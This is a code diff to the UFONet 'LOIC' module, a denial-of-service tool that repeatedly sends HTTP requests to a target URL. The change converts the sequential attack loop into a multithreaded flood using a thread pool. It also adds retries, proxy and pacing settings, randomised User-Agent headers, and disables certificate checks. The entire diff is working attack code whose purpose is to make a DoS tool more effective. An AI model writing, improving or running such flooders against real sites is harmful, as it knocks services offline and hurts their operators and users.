@@ -9,7 +9,8 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
-import sys, random
+import sys, random, threading
+from concurrent.futures import ThreadPoolExecutor
 try:
     import requests
     import urllib3
@@ -22,23 +23,31 @@ except ImportError:
     import requests
     import urllib3
     urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+from core.mods._attack_common import AttackConfig
 
 # UFONet DoS Web LOIC (Low Orbit Ion Cannon)
-def ionize(self, target, rounds, proxy, timeout):
-    n=0
-    try:
-        proxyD = { 
-              "http"  : proxy, 
-            }
-        for i in range(0, int(rounds)):
-            n=n+1
-            self.user_agent = random.choice(self.agents).strip()
-            headers = {'User-Agent': str(self.user_agent)}
+def ionize(self, target, rounds, proxy=None, timeout=5, config=None):
+    cfg = config if config is not None else AttackConfig(proxy=proxy, timeout=timeout)
+    proxies = cfg.proxies()
+    timeout_s = cfg.connect_timeout(5)
+    attempts = cfg.retries + 1
+    def pulse(index):
+        headers = cfg.headers()
+        if 'User-Agent' not in headers:
+            headers['User-Agent'] = str(random.choice(self.agents).strip())
+        for attempt in range(attempts):
             try:
-                r = requests.get(target, headers=headers, proxies=proxyD, verify=False, timeout=timeout)
-                print("[Info] [AI] [LOIC] Firing 'pulse' ["+str(n)+"] -> [HIT!]")
+                cfg.pace()
+                requests.get(target, headers=headers, proxies=proxies, verify=False, timeout=timeout_s)
+                print("[Info] [AI] [LOIC] Firing 'pulse' ["+str(index+1)+"] -> [HIT!]")
+                return
             except Exception:
-                print("[Error] [AI] LOIC: Failed to engage with 'pulse' ["+str(n)+"]")
+                if attempt + 1 >= attempts:
+                    print("[Error] [AI] LOIC: Failed to engage with 'pulse' ["+str(index+1)+"]")
+    workers = min(max(1, int(rounds)), cfg.worker_count())
+    try:
+        with ThreadPoolExecutor(max_workers=workers) as pool:
+            list(pool.map(pulse, range(int(rounds))))
     except Exception:
         print("[Error] [AI] [LOIC] Failing to engage... -> Is still target online? -> [Checking!]")
 
@@ -55,6 +64,6 @@ class LOIC(object):
         if not self.agents:
             self.agents = ['Mozilla/5.0 (UFONet-LOIC)']
 
-    def attacking(self, target, rounds, proxy, timeout=5):
+    def attacking(self, target, rounds, proxy=None, timeout=5, config=None):
         print("[Info] [AI] Low Orbit Ion Cannon (LOIC) is ready to fire: [" , rounds, "pulses ]")
-        ionize(self, target, rounds, proxy, timeout) # attack with LOIC using threading
+        ionize(self, target, rounds, proxy, timeout, config) # attack with LOIC using threading
